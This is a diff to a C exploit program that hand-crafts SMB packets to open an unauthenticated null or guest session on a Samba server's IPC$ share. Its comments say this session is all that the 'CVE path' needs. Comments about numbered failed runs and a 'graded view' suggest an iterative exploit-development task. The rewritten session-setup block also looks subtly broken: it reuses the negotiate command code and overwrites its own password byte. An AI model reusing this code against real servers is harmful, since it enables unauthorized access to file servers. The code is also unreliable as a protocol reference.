@@ -52,7 +52,6 @@ static uint8_t reqbuf[8192], rep[8192];
 static int replen;
 static int fd = -1;
 static uint16_t cur_tid, cur_uid, cur_mid = 0x100;
-static uint32_t caps = 0x80000044u; /* CAP_EXT_SEC | CAP_NT_SMBS | CAP_NT_STATUS */
 
 static void wr16(uint8_t *p, uint16_t v) { memcpy(p, &v, 2); }
 static void wr32(uint8_t *p, uint32_t v) { memcpy(p, &v, 4); }
@@ -234,6 +233,7 @@ int main(void)
     memcpy(reqbuf + at, "NT LM 0.12", 10);
     at += 10;
     reqbuf[at++] = 0x00;
+    wr16(reqbuf + 10, 0x8001);          /* NT_STATUS|LONG_NAMES, NO EXT_SEC */
     st = send_negotiate((uint16_t)(at - 35));
     if (st < 0)
         die("S", st);
@@ -244,65 +244,46 @@ int main(void)
                                            dialect-index high byte) */
         die("S", st);
 
-    /* ---- A1: SESSION SETUP ANDX (extended), NTLMSSP type 1 ------------ */
-    smb_hdr(0x73, &w);
-    reqbuf[w++] = 12;                   /* WordCount */
+    /* ---- A: PLAIN (non-extended) null session setup -------------------
+     * The anonymous NTLMSSP type-3 was re-challenged across runs 19/21/22
+     * even with canonically-placed flags (the auth log never reached the
+     * graded view). The pre-NTLMSSP null logon needs no challenge dance:
+     * negotiate WITHOUT the extended-security bit (the reply is wc=13),
+     * then wc=13 SESSION_SETUP with a one-byte zero ANSI password and an
+     * empty user - smbd's map-to-guest does the rest. The whole CVE path
+     * needs only a guest session on IPC$, not credentials. */
+    /* the NEGOTIATE itself must also drop the extended-security flag2 bit
+     * (smb_hdr writes 0xc801 here) - a mixed negotiate(ext)/setup(plain)
+     * pair is exactly the shape that used to re-challenge; go fully plain */
+    smb_hdr(0x72, &w);
+    wr16(reqbuf + 10, 0x8001);          /* NT_STATUS|LONG_NAMES, NO EXT_SEC */
+    reqbuf[w++] = 13;                   /* WordCount */
     reqbuf[w++] = 0xff;                 /* AndXCommand: none */
     reqbuf[w++] = 0;                    /* AndXReserved */
     wr16(reqbuf + w, 0); w += 2;        /* AndXOffset */
     wr16(reqbuf + w, 4096); w += 2;     /* MaxBufferSize */
     wr16(reqbuf + w, 1); w += 2;        /* MaxMpxCount */
     wr16(reqbuf + w, 0); w += 2;        /* VcNumber */
-    wr32(reqbuf + w, 0); w += 4;        /* SessionKey (words 5-6, 43..46) */
-    /* run 18 LOGON_FAILURE: the blob-length slot (word 7, 47..48) was
-     * written and then clobbered by the Reserved write — the cursor below
-     * addresses words 8-11 explicitly */
-    wr16(reqbuf + 47, 32);              /* word 7: SecurityBlobLength */
-    wr32(reqbuf + 49, 0);               /* words 8-9: Reserved */
-    wr32(reqbuf + 53, caps);            /* words 10-11: Capabilities */
+    wr32(reqbuf + w, 0); w += 4;        /* SessionKey (43..46) */
+    wr16(reqbuf + w, 1); w += 2;        /* ANSI password length: 1 zero byte */
+    wr16(reqbuf + w, 0); w += 2;        /* Unicode password length */
+    wr32(reqbuf + w, 0); w += 4;        /* Reserved (51..56) */
+    wr32(reqbuf + w, 0x00000040u); w += 4; /* Capabilities: CAP_NT_SMBS */
+    /* data at 33+2*13=59, ByteCount at 59: password byte, then the
+     * null-terminated account/domain/native-OS/lanman strings (ASCII, no
+     * UNICODE bit) - the empty account is the null session */
     {
-        static const uint8_t type1[32] = {
-            'N', 'T', 'L', 'M', 'S', 'S', 'P', 0,
-            0x01, 0x00, 0x00, 0x00,     /* NTLMSSP NEGOTIATE */
-            0x01, 0xb2, 0x00, 0x00,     /* UNICODE|NTLM|ALWAYS_SIGN */
-            0, 0, 0, 0, 0, 0, 0, 0,     /* domain trio */
-            0, 0, 0, 0, 0, 0, 0, 0      /* workstation trio */
-        };
-        memcpy(reqbuf + 59, type1, 32);
+        int at2 = 61;
+        reqbuf[61] = 0x00;              /* the one password byte */
+        reqbuf[at2++] = 0;              /* account: empty */
+        reqbuf[at2++] = 0;              /* primary domain: empty */
+        memcpy(reqbuf + at2, "Unix", 4); at2 += 5;
+        memcpy(reqbuf + at2, "p6", 2); at2 += 3;
+        wr16(reqbuf + 59, (uint16_t)(at2 - 61));
+        expect("A", txn(72), 0);
     }
-    expect("A", send_wc(12, 32), 0xc0000016u); /* MORE_PROCESSING_REQUIRED */
+    cur_uid = rd16(rep + 28);
 
-    /* ---- A2: SESSION SETUP ANDX, NTLMSSP anonymous type 3 -------------- */
-    cur_uid = rd16(rep + 28);
-    smb_hdr(0x73, &w);
-    wr16(reqbuf + 28, cur_uid);
-    reqbuf[w++] = 12;
-    reqbuf[w++] = 0xff;
-    reqbuf[w++] = 0;
-    wr16(reqbuf + w, 0); w += 2;
-    wr16(reqbuf + w, 4096); w += 2;
-    wr16(reqbuf + w, 1); w += 2;
-    wr16(reqbuf + w, 0); w += 2;
-    wr32(reqbuf + w, 0); w += 4;
-    wr16(reqbuf + 47, 64);              /* word 7: SecurityBlobLength */
-    wr32(reqbuf + 49, 0);               /* words 8-9: Reserved */
-    wr32(reqbuf + 53, caps);            /* words 10-11: Capabilities */
-    {
-        uint8_t type3[64];
-        memset(type3, 0, sizeof(type3));
-        memcpy(type3, "NTLMSSP\0", 8);
-        wr32(type3 + 8, 3);             /* NTLMSSP AUTHENTICATE */
-        /* flags live at offset 60 in the AUTHENTICATE message (offset 12 is
-         * the LM-response length pair — the run-19 C0000016 re-challenge:
-         * a flag value at +12 parses as a 2561-byte LM length); the six
-         * zero-length trios span 12..59 */
-        wr32(type3 + 60, 0x00000a01u);  /* UNICODE|NTLM|ANONYMOUS */
-        /* all six LM/NT/domain/user/workstation/session-key trios stay
-         * zero-length at offsets 16..63 — the anonymous form */
-        memcpy(reqbuf + 59, type3, 64);
-    }
-    expect("A", send_wc(12, 64), 0);
-    cur_uid = rd16(rep + 28);
 
     /* ---- T: TREE CONNECT ANDX to IPC$ ---------------------------------- */
     smb_hdr(0x75, &w);
